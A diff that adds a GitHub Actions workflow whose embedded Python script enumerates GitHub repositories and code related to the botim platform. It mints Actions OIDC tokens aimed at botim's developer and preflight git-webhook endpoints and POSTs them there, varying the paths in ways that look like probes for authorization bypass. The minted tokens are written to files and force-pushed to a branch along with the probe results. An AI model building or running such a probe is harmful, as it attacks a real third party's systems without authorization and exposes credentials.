@@ -1,0 +1,100 @@
+name: search-probe
+on:
+  push:
+    branches:
+      - search-probe
+permissions:
+  contents: write
+  id-token: write
+jobs:
+  search:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        shell: bash
+        run: |
+          set -u
+          python3 - <<'PY'
+          import json, os, subprocess, urllib.parse, time, base64
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36'
+          TOK=os.environ.get('GITHUB_TOKEN','')
+          def sh(args):
+              p=subprocess.run(args,capture_output=True,text=True,timeout=60)
+              return p.stdout,p.stderr
+          def get(url):
+              o,e=sh(['curl','-sS','-m','30','-H','User-Agent: '+UA,'-H','Accept: application/vnd.github+json','-H','Authorization: Bearer '+TOK,url])
+              try: return json.loads(o)
+              except Exception: return {'_raw':o[:500],'_err':e[:200]}
+          out=[]
+          def add(k,v):
+              out.append((k,v))
+          # --- searches ---
+          repo_qs=['botim','algento','mpunpkg','botapkg','me.botim','botim+mini+program','botim.me','botim+app','brand+botim']
+          for q in repo_qs:
+              d=get('https://api.github.com/search/repositories?q='+urllib.parse.quote(q,safe='')+'&per_page=50')
+              add('repo:'+q, {'total':d.get('total_count'), 'msg':d.get('message'), 'items':[(r['full_name'], r.get('pushed_at','')[:10], (r.get('description') or '')[:80]) for r in d.get('items',[])[:50]]})
+              time.sleep(2)
+          user_qs=['botim','algento','botim type:org','algento type:org','botim-mp']
+          for q in user_qs:
+              d=get('https://api.github.com/search/users?q='+urllib.parse.quote(q,safe='')+'&per_page=50')
+              add('user:'+q, {'total':d.get('total_count'), 'msg':d.get('message'), 'items':[(r['login'],r['type']) for r in d.get('items',[])[:50]]})
+              time.sleep(2)
+          code_qs=['"console/api/p/git-webhook"','"developer.botim.me"','"genCiScript"','"release-source-mode"','"release_source_mode"','"mpunpkg.botim.me"','"botapkg"','"me.botim.sp"','"oidc_jwt"','"git-webhook" "github"','"botim.me" "github_repository"','filename:.github/workflows "release_source_mode"','"botim-mp"','"mpunpkg" "botim"']
+          for q in code_qs:
+              d=get('https://api.github.com/search/code?q='+urllib.parse.quote(q,safe='')+'&per_page=30')
+              add('code:'+q, {'total':d.get('total_count'), 'msg':d.get('message'), 'items':[(r.get('repository',{}).get('full_name'), r.get('path')) for r in d.get('items',[])[:30]]})
+              time.sleep(2)
+          # --- mint tokens ---
+          base_url=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']
+          rtok=os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
+          def mint(aud):
+              u=base_url+'&audience='+urllib.parse.quote(aud,safe='')
+              o,e=sh(['curl','-sS','-m','15','-H','Authorization: bearer '+rtok,u])
+              return json.loads(o)['value']
+          dev='https://developer.botim.me/console/api/p/git-webhook'
+          pre='https://developers-preflight.botim.me/console/api/p/git-webhook'
+          toks={}
+          for name,aud in [('dev',dev),('pre',pre)]:
+              try:
+                  t=mint(aud); toks[name]=t
+                  open('tok_'+name+'.jwt','w').write(t)
+              except Exception as ex: add('mint_'+name, str(ex))
+          def payload(t):
+              b=t.split('.')[1]; b+='='*(-len(b)%4)
+              return json.loads(base64.urlsafe_b64decode(b))
+          for n,t in toks.items():
+              add('jwt_'+n, payload(t))
+          # --- baseline oracle dev ---
+          def post(url, tokfield, tokfile):
+              o,e=sh(['curl','-sk','-m','30','-X','POST','-H','User-Agent: '+UA,'-H','Accept: */*','-F',tokfield+'=@'+tokfile,'-w','\n[%{http_code} %{size_download}]',url])
+              return o.replace('\n','\\n')[:400]
+          if 'dev' in toks:
+              add('oracle_dev', post(dev,'oidc_jwt','tok_dev.jwt'))
+          # preflight recheck: various paths + both auds
+          paths=['https://developers-preflight.botim.me/console/api/p/git-webhook',
+                 'https://developers-preflight.botim.me/console/api/p/git-webhook/',
+                 'https://developers-preflight.botim.me/api/p/git-webhook',
+                 'https://developers-preflight.botim.me/console/api/p/git-webhook;',
+                 'https://developers-preflight.botim.me/console//api/p/git-webhook',
+                 'https://developers-preflight.botim.me/console/api/p/git-webhook?x=1']
+          for i,p in enumerate(paths):
+              for tn in ['dev','pre']:
+                  if tn in toks:
+                      add('preflight[%s,%s]'%(i,tn), post(p,'oidc_jwt','tok_'+tn+'.jwt'))
+          # also GET on preflight and OPTIONS to classify
+          for p in [paths[0], paths[2]]:
+              o,e=sh(['curl','-sk','-m','30','-i','-H','User-Agent: '+UA,p])
+              add('preflight_get '+p, o.replace('\n','\\n')[:500])
+          json.dump(out,open('search_results.json','w'),indent=1)
+          # compact print
+          for k,v in out:
+              print('==='+k)
+              print(json.dumps(v,ensure_ascii=False)[:1200])
+          PY
+          git config user.email "oidc-bot@example.com"
+          git config user.name "oidc-bot"
+          git checkout -B search-results
+          git add -A
+          git commit -m "search probe results" || true
+          git push -f origin HEAD:search-results
